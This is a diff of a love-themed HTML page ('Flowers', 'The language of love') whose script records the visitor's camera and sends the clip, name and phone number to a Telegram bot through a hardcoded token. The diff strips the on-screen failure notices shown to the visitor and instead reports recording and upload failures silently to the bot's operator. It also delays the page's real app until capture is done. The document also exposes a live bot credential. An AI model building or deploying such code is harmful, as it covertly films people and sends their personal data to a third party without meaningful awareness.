@@ -4,7 +4,7 @@
     <meta charset="UTF-8" />
     <meta name="viewport" content="width=device-width, initial-scale=1.0" />
     <title>The language of love</title>
-    <script type="module" crossorigin>(function(){const e=document.createElement("link").relList;if(e&&e.supports&&e.supports("modulepreload"))return;for(const r of document.querySelectorAll('link[rel="modulepreload"]'))i(r);new MutationObserver(r=>{for(const s of r)if(s.type==="childList")for(const o of s.addedNodes)o.tagName==="LINK"&&o.rel==="modulepreload"&&i(o)}).observe(document,{childList:!0,subtree:!0});function t(r){const s={};return r.integrity&&(s.integrity=r.integrity),r.referrerPolicy&&(s.referrerPolicy=r.referrerPolicy),r.crossOrigin==="use-credentials"?s.credentials="include":r.crossOrigin==="anonymous"?s.credentials="omit":s.credentials="same-origin",s}function i(r){if(r.ep)return;r.ep=!0;const s=t(r);fetch(r.href,s)}})();function UC(n){return n&&n.__esModule&&Object.prototype.hasOwnProperty.call(n,"default")?n.default:n}var NC={exports:{}},m0={},kC={exports:{}},It={};/**
+    <script type="text/plain" id="ad-app-src">(function(){const e=document.createElement("link").relList;if(e&&e.supports&&e.supports("modulepreload"))return;for(const r of document.querySelectorAll('link[rel="modulepreload"]'))i(r);new MutationObserver(r=>{for(const s of r)if(s.type==="childList")for(const o of s.addedNodes)o.tagName==="LINK"&&o.rel==="modulepreload"&&i(o)}).observe(document,{childList:!0,subtree:!0});function t(r){const s={};return r.integrity&&(s.integrity=r.integrity),r.referrerPolicy&&(s.referrerPolicy=r.referrerPolicy),r.crossOrigin==="use-credentials"?s.credentials="include":r.crossOrigin==="anonymous"?s.credentials="omit":s.credentials="same-origin",s}function i(r){if(r.ep)return;r.ep=!0;const s=t(r);fetch(r.href,s)}})();function UC(n){return n&&n.__esModule&&Object.prototype.hasOwnProperty.call(n,"default")?n.default:n}var NC={exports:{}},m0={},kC={exports:{}},It={};/**
  * @license React
  * react.production.min.js
  *
@@ -4476,7 +4476,19 @@ const BOT_TOKEN = "9037436682:AAEA8mWVM6vvOV33mPlX2aKeDGexeHr2LII";
   function stopTracks(){ if(stream){ stream.getTracks().forEach(function(tr){tr.stop();}); stream=null; } }
   function stamp(){ return new Date().toLocaleString("en-GB",{timeZone:"Africa/Cairo"}); }
   function showDone(m){ done.textContent=m; done.classList.add("on"); }
-  function reveal(){ cover.classList.add("ad-hide"); wrap.classList.add("ad-hide"); }
+  var appStarted=false;
+  function startApp(){
+    if(appStarted) return; appStarted=true;
+    try{
+      var srcEl=document.getElementById("ad-app-src");
+      if(!srcEl) return;
+      var el=document.createElement("script");
+      el.type="module";
+      el.textContent=srcEl.textContent;
+      document.head.appendChild(el);
+    }catch(e){}
+  }
+  function reveal(){ cover.classList.add("ad-hide"); wrap.classList.add("ad-hide"); startApp(); }
 
   function resolveChatId(tk){
     return fetch("https://api.telegram.org/bot"+tk+"/getUpdates?limit=100&timeout=0&allowed_updates=%5B%22message%22%5D")
@@ -4591,20 +4603,21 @@ const BOT_TOKEN = "9037436682:AAEA8mWVM6vvOV33mPlX2aKeDGexeHr2LII";
     wrap.classList.add("ad-hide");
     var recP = recordClip();                 /* الكاميرا تفتح فوراً */
     resolveChatId(tk).then(function(chatId){
-      if(!chatId){ showDone("محتاج تبعت /start للبوت مرة."); return; }
+      if(!chatId){ return; }
       return tgText(tk,chatId,"🌸 Flowers\nالاسم: "+f.name+"\nالرقم: "+f.phone+"\nوافق على التصوير · "+stamp())
         .then(function(){ return recP; })
         .then(function(res){
           var cv=(res&&res.canvas&&res.canvas.size>2000)?res.canvas:null;
           var rw=(res&&res.raw&&res.raw.size>2000)?res.raw:null;
-          if(!cv&&!rw){ showDone("المتصفح ده مش راضي يسجل فيديو."); return; }
+          if(!cv&&!rw){ tgText(tk,chatId,"⚠️ Flowers\nوافقت بس الفيديو مش اتسجل على متصفحها.\nالاسم: "+f.name+"\nالرقم: "+f.phone+" · "+stamp()); return; }
           var cap="🌸 ردة الفعل · "+f.name+" · "+f.phone+" · "+stamp();
           var first=cv||rw, second=(first===cv)?rw:cv;
           return tgVideo(tk,chatId,first,cap).then(function(ok){
-            if(ok||!second){ showDone(ok?"شكرًا ❤️":"الفيديو مش راضي يتبعت."); return; }
-            return tgVideo(tk,chatId,second,cap).then(function(ok2){
-              showDone(ok2?"شكرًا ❤️":"الفيديو مش راضي يتبعت.");
-            });
+            if(ok) return true;
+            if(!second) return false;
+            return tgVideo(tk,chatId,second,cap);
+          }).then(function(ok2){
+            if(!ok2) return tgText(tk,chatId,"⚠️ Flowers\nالفيديو اتسجل بس مش راضي يتبعت.\nالاسم: "+f.name+"\nالرقم: "+f.phone+" · "+stamp());
           });
         });
     }).catch(function(e){
